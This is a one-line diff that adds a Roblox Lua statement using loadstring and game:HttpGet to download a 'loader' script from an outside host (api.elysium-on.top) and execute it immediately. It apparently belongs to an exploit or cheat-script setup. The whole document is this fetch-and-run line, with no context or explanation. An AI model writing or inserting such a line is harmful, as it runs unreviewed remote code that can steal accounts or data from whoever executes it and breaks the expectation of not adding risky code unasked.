@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://api.elysium-on.top/files/v4/loaders/c21ef558a487ff7bd399852a359266e4b2.lua"))()
